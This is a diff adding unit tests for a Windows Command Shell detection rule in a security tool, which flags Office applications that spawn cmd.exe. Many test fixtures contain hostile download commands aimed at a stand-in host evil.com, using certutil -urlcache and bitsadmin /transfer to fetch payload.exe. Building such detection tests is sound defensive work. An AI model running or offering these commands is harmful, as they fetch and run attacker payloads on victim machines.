@@ -20,6 +20,7 @@ from __future__ import annotations
 from sentinelforge.detection.base import Severity
 from sentinelforge.detection.powershell import SuspiciousPowerShellRule
 from sentinelforge.detection.processtree import SuspiciousProcessTreeRule
+from sentinelforge.detection.windows_command_shell import WindowsCommandShellRule
 from sentinelforge.ingestion.normalizer import (
     NormalizedEvent,
     ProcessInfo,
@@ -325,6 +326,407 @@ def test_scenario_library_registers_st018_st019() -> None:
     assert st019.classification == "benign"
     assert st019.expected_detection_category == "none"
     assert st019.att_ck_candidate_mappings == ()
+
+
+# ----------------------------------------------------------- Windows Command Shell
+# T1059.003 — Windows Command Shell
+# ---------------------------------------------------------------------------
+
+
+def _cmd_command(
+    command_line: str,
+    event_id: str = "evt-cmd",
+    parent_name: str | None = None,
+    parent_ppid: int | None = None,
+    parent_pid: int | None = None,
+    ppid: int | None = None,
+    pid: int | None = None,
+    host: str = "host-1",
+    user: str = "user-1",
+    process_guid: str | None = None,
+    parent_process_guid: str | None = None,
+):
+    parent_raw = {
+        "event_id": f"{event_id}-parent",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": user,
+        "host": host,
+        "process": {
+            "name": parent_name,
+            "command_line": f"{parent_name}.exe",
+            "ppid": parent_ppid,
+            "pid": parent_pid,
+        },
+    }
+    if parent_process_guid is not None:
+        parent_raw["process"]["ProcessGuid"] = parent_process_guid
+    child_raw = {
+        "event_id": event_id,
+        "timestamp": "2024-01-01T00:00:01Z",
+        "event_type": "process.create",
+        "user": user,
+        "host": host,
+        "process": {
+            "name": "cmd.exe",
+            "command_line": command_line,
+            "ppid": ppid if ppid is not None else parent_pid,
+            "pid": pid,
+        },
+    }
+    if process_guid is not None:
+        child_raw["process"]["ProcessGuid"] = process_guid
+    if parent_process_guid is not None:
+        child_raw["process"]["ParentProcessGuid"] = parent_process_guid
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user=user,
+        host=host,
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user=user,
+            process_guid=parent_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    child_event = NormalizedEvent(
+        event_id=child_raw["event_id"],
+        timestamp=child_raw["timestamp"],
+        source="jsonl",
+        raw=child_raw,
+        event_type="process.create",
+        user=user,
+        host=host,
+        process=ProcessInfo(
+            name=child_raw["process"]["name"],
+            command_line=child_raw["process"]["command_line"],
+            ppid=child_raw["process"]["ppid"],
+            pid=child_raw["process"]["pid"],
+            user=user,
+            process_guid=child_raw["process"].get("ProcessGuid"),
+            parent_process_guid=child_raw["process"].get("ParentProcessGuid"),
+        ),
+    )
+    return parent_event, child_event
+
+
+def test_cmd_exe_from_word_with_suspicious_command_triggers() -> None:
+    """Word spawning cmd.exe with certutil download triggers alert."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-01",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert len(results) == 1
+    assert results[0].metadata["indicators"] == ["certutil_download"]
+    assert results[0].metadata["parent_name"] == "winword"
+    assert results[0].metadata["confidence"] == "high"
+    assert len(results[0].evidence) == 2  # parent + child
+    assert results[0].evidence[0].raw == parent.raw
+    assert results[0].evidence[1].raw == child.raw
+
+
+def test_cmd_exe_from_excel_with_bitsadmin_triggers() -> None:
+    """Excel spawning cmd.exe with bitsadmin triggers alert."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-02",
+        parent_name="EXCEL.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="cmd.exe /c bitsadmin /transfer myJob http://evil.com/file.exe C:\\file.exe",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert len(results) == 1
+    assert results[0].metadata["indicators"] == ["bitsadmin_download"]
+    assert results[0].metadata["parent_name"] == "excel"
+
+
+def test_cmd_exe_from_explorer_no_alert() -> None:
+    """explorer.exe spawning cmd.exe with ordinary command does not alert."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-03",
+        parent_name="explorer.exe",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="cmd.exe /c dir C:\\Users",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_cmd_exe_basic_command_no_alert() -> None:
+    """cmd.exe with ordinary administrative command does not alert."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-04",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="cmd.exe /c echo hello",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_cmd_exe_suspicious_parent_ordinary_command_no_alert() -> None:
+    """Suspicious parent with ordinary command line does not alert."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-05",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="cmd.exe /c whoami",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_cmd_exe_suspicious_command_without_parent_no_alert() -> None:
+    """Suspicious command without adequate parent context does not alert."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-06",
+        parent_name="explorer.exe",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_cmd_exe_missing_ppid_no_alert() -> None:
+    """cmd.exe event with missing PPID cannot establish parent context."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-07",
+        parent_name="WINWORD.EXE",
+        parent_pid=None,
+        pid=200,
+        ppid=None,
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_cmd_exe_pid_reuse_no_alert() -> None:
+    """Two processes with same PID on same host but different GUIDs:
+    ambiguous parent match must not alert."""
+    parent1, child = _cmd_command(
+        event_id="evt-cmd-08",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        process_guid="{AAAA-1111}",
+        parent_process_guid="{BBBB-2222}",
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    # Second parent with same (host, pid) but different GUID — ambiguous.
+    parent2_raw = {
+        "event_id": "evt-cmd-08-parent2",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+            "ProcessGuid": "{CCCC-3333}",
+        },
+    }
+    parent2_event = NormalizedEvent(
+        event_id=parent2_raw["event_id"],
+        timestamp=parent2_raw["timestamp"],
+        source="jsonl",
+        raw=parent2_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent2_raw["process"]["name"],
+            command_line=parent2_raw["process"]["command_line"],
+            ppid=parent2_raw["process"]["ppid"],
+            pid=parent2_raw["process"]["pid"],
+            user="user-1",
+            process_guid=parent2_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent1, parent2_event, child])
+    # GUID-based parent matching disambiguates PID reuse -> 1 alert from GUID-matched parent
+    assert len(results) == 1
+    assert results[0].metadata["parent_name"] == "winword"
+
+
+def test_cmd_exe_guid_based_parent_matching() -> None:
+    """ProcessGuid-based parent matching works when PID is reused."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-09",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        process_guid="{AAAA-1111}",
+        parent_process_guid="{BBBB-2222}",
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    # Second process with same PID but different GUID — GUID match should win.
+    parent2_raw = {
+        "event_id": "evt-cmd-09-parent2",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+            "ProcessGuid": "{CCCC-3333}",
+        },
+    }
+    parent2_event = NormalizedEvent(
+        event_id=parent2_raw["event_id"],
+        timestamp=parent2_raw["timestamp"],
+        source="jsonl",
+        raw=parent2_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent2_raw["process"]["name"],
+            command_line=parent2_raw["process"]["command_line"],
+            ppid=parent2_raw["process"]["ppid"],
+            pid=parent2_raw["process"]["pid"],
+            user="user-1",
+            process_guid=parent2_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    results = WindowsCommandShellRule().evaluate([parent, parent2_event, child])
+    # Only one alert, from the GUID-matched parent
+    assert len(results) == 1
+    assert results[0].metadata["parent_name"] == "winword"
+
+
+def test_cmd_exe_guid_exists_no_match_fail_closed() -> None:
+    """ParentProcessGuid set but matches no parent -> fail closed, no PID fallback."""
+    parent_raw = {
+        "event_id": "evt-cmd-10-parent",
+        "timestamp": "2024-01-01T00:00:00Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "WINWORD.EXE",
+            "command_line": "WINWORD.EXE /safe",
+            "ppid": None,
+            "pid": 100,
+            "ProcessGuid": "{BBBB-2222}",
+        },
+    }
+    child_raw = {
+        "event_id": "evt-cmd-10",
+        "timestamp": "2024-01-01T00:00:01Z",
+        "event_type": "process.create",
+        "user": "user-1",
+        "host": "host-1",
+        "process": {
+            "name": "cmd.exe",
+            "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+            "ppid": 100,
+            "pid": 200,
+            "ProcessGuid": "{AAAA-1111}",
+            "ParentProcessGuid": "{NONEXISTENT-GUID}",
+        },
+    }
+    parent_event = NormalizedEvent(
+        event_id=parent_raw["event_id"],
+        timestamp=parent_raw["timestamp"],
+        source="jsonl",
+        raw=parent_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=parent_raw["process"]["name"],
+            command_line=parent_raw["process"]["command_line"],
+            ppid=parent_raw["process"]["ppid"],
+            pid=parent_raw["process"]["pid"],
+            user="user-1",
+            process_guid=parent_raw["process"].get("ProcessGuid"),
+        ),
+    )
+    child_event = NormalizedEvent(
+        event_id=child_raw["event_id"],
+        timestamp=child_raw["timestamp"],
+        source="jsonl",
+        raw=child_raw,
+        event_type="process.create",
+        user="user-1",
+        host="host-1",
+        process=ProcessInfo(
+            name=child_raw["process"]["name"],
+            command_line=child_raw["process"]["command_line"],
+            ppid=child_raw["process"]["ppid"],
+            pid=child_raw["process"]["pid"],
+            user="user-1",
+            process_guid=child_raw["process"].get("ProcessGuid"),
+            parent_process_guid=child_raw["process"].get("ParentProcessGuid"),
+        ),
+    )
+    # Even though PID 100 exists on host-1, GUID is present and unmatched -> fail closed
+    results = WindowsCommandShellRule().evaluate([parent_event, child_event])
+    assert results == []
+
+
+def test_cmd_exe_missing_host_no_alert() -> None:
+    """Missing host identity -> no unreliable cross-host correlation."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-11",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        host=None,
+        process_guid="{AAAA-1111}",
+        parent_process_guid="{BBBB-2222}",
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    results = WindowsCommandShellRule().evaluate([parent, child])
+    assert results == []
+
+
+def test_cmd_exe_out_of_order_events() -> None:
+    """Child event supplied before parent event still resolves correctly."""
+    parent, child = _cmd_command(
+        event_id="evt-cmd-12",
+        parent_name="WINWORD.EXE",
+        parent_pid=100,
+        pid=200,
+        ppid=100,
+        process_guid="{AAAA-1111}",
+        parent_process_guid="{BBBB-2222}",
+        command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:payload.exe",
+    )
+    # Supply child before parent (out of chronological order)
+    results = WindowsCommandShellRule().evaluate([child, parent])
+    assert len(results) == 1
+    assert results[0].metadata["parent_name"] == "winword"
 
 
 def test_st018_st019_ground_truth_labels() -> None:
